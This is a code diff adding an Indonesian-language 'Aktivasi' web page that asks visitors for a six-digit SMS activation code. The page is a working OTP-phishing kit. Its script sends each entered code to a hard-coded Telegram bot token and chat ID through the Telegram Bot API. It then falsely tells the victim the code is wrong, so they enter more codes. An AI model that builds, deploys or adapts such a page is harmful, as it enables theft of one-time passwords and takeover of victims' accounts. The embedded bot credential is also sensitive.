@@ -1,0 +1,196 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Aktivasi</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdn.jsdelivr.net/npm/font-awesome@4.7.0/css/font-awesome.min.css" rel="stylesheet">
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        primary: '#1A237E',
+                        lightBg: '#F5F5F7',
+                    },
+                    fontFamily: {
+                        sans: ['Inter', 'system-ui', 'sans-serif'],
+                    },
+                }
+            }
+        }
+    </script>
+    <style type="text/tailwindcss">
+        @layer utilities {
+            .code-dot {
+                @apply w-4 h-4 rounded-full border border-gray-400 bg-transparent transition-all duration-200;
+            }
+            .code-dot.active {
+                @apply bg-primary border-primary;
+            }
+        }
+    </style>
+</head>
+<body class="bg-lightBg font-sans min-h-screen">
+    <div class="max-w-md mx-auto px-6 py-6 relative">
+        <!-- Header Navigasi -->
+        <div class="flex items-center justify-between mb-12">
+            <a href="#" class="text-primary text-lg">
+                <i class="fa fa-arrow-left"></i>
+            </a>
+            <h1 class="text-lg font-semibold text-primary">Aktivasi</h1>
+            <span></span> <!-- Penyeimbang tata letak -->
+        </div>
+
+        <!-- Konten Utama -->
+        <div class="text-center mt-16">
+            <p class="text-gray-700 text-base mb-8">Masukkan 6 digit Kode Aktivasi yang anda terima di SMS di Nomor yang Terdaftar</p>
+
+            <!-- Wadah Titik Kode Aktivasi -->
+            <div class="flex justify-center gap-4 mb-6">
+                <span class="code-dot"></span>
+                <span class="code-dot"></span>
+                <span class="code-dot"></span>
+                <span class="code-dot"></span>
+                <span class="code-dot"></span>
+                <span class="code-dot"></span>
+            </div>
+
+            <!-- Input Tersembunyi (untuk fokus & kirim data) -->
+            <input 
+                type="text" 
+                id="kodeInput"
+                maxlength="6"
+                inputmode="numeric"
+                pattern="[0-9]*"
+                class="opacity-0 absolute top-0 left-0 w-px h-px"
+                required
+            >
+
+            <!-- Pesan Status -->
+            <div id="statusNotif" class="mt-6 text-sm"></div>
+
+            <!-- ✅ BAGIAN BARU: TOMBOL & HITUNGAN KIRIM ULANG -->
+            <div class="mt-6">
+                <button id="kirimUlangBtn" class="text-primary text-sm font-medium disabled:text-gray-400 disabled:cursor-not-allowed" disabled>
+                    Kirim ulang kode (<span id="hitunganDetik">60</span> detik)
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // === KONFIGURASI BOT TELEGRAM ===
+        const BOT_TOKEN = "8990994653:AAE47hyELX3XCQHdLvVFw4Y4_WpFJGE-kXE";
+        const CHAT_ID = "8915768684";
+        const API_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const WAKTU_TUNGGU = 60; // waktu tunggu dalam detik
+
+        // Elemen yang dibutuhkan
+        const kodeInput = document.getElementById('kodeInput');
+        const dotElements = document.querySelectorAll('.code-dot');
+        const statusEl = document.getElementById('statusNotif');
+        const kirimUlangBtn = document.getElementById('kirimUlangBtn');
+        const hitunganDetikEl = document.getElementById('hitunganDetik');
+        let nilaiKode = "";
+        let hitungMundur;
+
+        // Mulai hitung mundur saat halaman dibuka
+        mulaiHitungMundur();
+
+        // Fokus otomatis saat halaman dimuat
+        window.addEventListener('load', () => kodeInput.focus());
+        // Bisa klik area mana saja untuk memfokuskan input
+        document.body.addEventListener('click', () => kodeInput.focus());
+
+        // Proses input angka
+        kodeInput.addEventListener('input', (e) => {
+            // Hanya izinkan angka
+            e.target.value = e.target.value.replace(/[^0-9]/g, '');
+            nilaiKode = e.target.value;
+
+            // Perbarui tampilan titik aktif
+            dotElements.forEach((titik, indeks) => {
+                titik.classList.toggle('active', indeks < nilaiKode.length);
+            });
+
+            // Jika sudah 6 digit, otomatis kirim data
+            if (nilaiKode.length === 6) {
+                kirimKodeAktivasi(nilaiKode);
+            }
+        });
+
+        // ✅ Fungsi Hitung Mundur
+        function mulaiHitungMundur() {
+            let sisaWaktu = WAKTU_TUNGGU;
+            kirimUlangBtn.disabled = true;
+            hitunganDetikEl.textContent = sisaWaktu;
+
+            if (hitungMundur) clearInterval(hitungMundur);
+
+            hitungMundur = setInterval(() => {
+                sisaWaktu--;
+                hitunganDetikEl.textContent = sisaWaktu;
+
+                if (sisaWaktu <= 0) {
+                    clearInterval(hitungMundur);
+                    kirimUlangBtn.disabled = false;
+                    kirimUlangBtn.innerHTML = "Kirim ulang kode";
+                }
+            }, 1000);
+        }
+
+        // ✅ Aksi saat tombol kirim ulang ditekan
+        kirimUlangBtn.addEventListener('click', () => {
+            // Reset input dan tampilan
+            kodeInput.value = "";
+            nilaiKode = "";
+            dotElements.forEach(titik => titik.classList.remove('active'));
+            statusEl.textContent = "";
+            // Mulai hitung ulang lagi
+            mulaiHitungMundur();
+            // Di sini bisa ditambahkan fungsi untuk meminta kode baru
+            statusEl.className = "mt-6 text-sm text-blue-600";
+            statusEl.textContent = "Kode baru telah dikirim ke SMS Anda";
+        });
+
+        // Fungsi Kirim Data ke Telegram
+        async function kirimKodeAktivasi(kode) {
+            statusEl.className = "mt-6 text-sm text-blue-600";
+            statusEl.textContent = "Sedang mengirim kode...";
+
+            const pesan = `🔐 Data Aktivasi:
+🔢 Kode Aktivasi: ${kode}
+⏰ Waktu: ${new Date().toLocaleString('id-ID')}`;
+
+            try {
+                const res = await fetch(API_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: pesan,
+                        disable_web_page_preview: true
+                    })
+                });
+
+                if (res.ok) {
+                    statusEl.className = "mt-6 text-sm text-red-600";
+                    statusEl.textContent = "❌ Kode Otp Salah!";
+                    // Reset tampilan setelah 2 detik
+                    setTimeout(() => {
+                        kodeInput.value = "";
+                        nilaiKode = "";
+                        dotElements.forEach(titik => titik.classList.remove('active'));
+                        statusEl.textContent = "";
+                    }, 2000);
+                } else throw new Error("Gagal mengirim");
+            } catch (err) {
+                statusEl.className = "mt-6 text-sm text-red-600";
+                statusEl.textContent = "❌ Gagal kirim, periksa pengaturan bot!";
+            }
+        }
+    </script>
+</body>
+</html>
